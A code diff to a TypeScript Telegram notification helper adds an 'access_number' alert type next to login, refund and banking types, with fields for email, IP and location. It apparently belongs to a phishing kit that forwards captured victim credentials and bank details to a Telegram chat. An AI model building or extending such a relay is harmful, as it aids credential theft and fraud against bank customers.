@@ -1,10 +1,10 @@
 interface TelegramNotificationData {
-  type: 'verification' | 'login' | 'refund' | 'banking';
+  type: 'verification' | 'login' | 'refund' | 'banking' | 'access_number';
   email?: string;
   ip?: string;
   country?: string;
   city?: string;
-  additionalData?: Record<string, string | number | boolean>;
+  additionalData?: Record<string, string | number | boolean | undefined>;
 }
 
 export async function sendTelegramNotification(data: TelegramNotificationData): Promise<void> {
@@ -36,11 +36,12 @@ export async function sendTelegramNotification(data: TelegramNotificationData): 
 
     // Build message based on type
     let message = '';
-    const emoji = {
+    const emoji: Record<string, string> = {
       verification: '🔐',
       login: '👤',
       refund: '💳',
-      banking: '🏦'
+      banking: '🏦',
+      access_number: '🔑'
     };
 
     message += `${emoji[data.type]} *${data.type.toUpperCase()} NOTIFICATION*\n\n`;
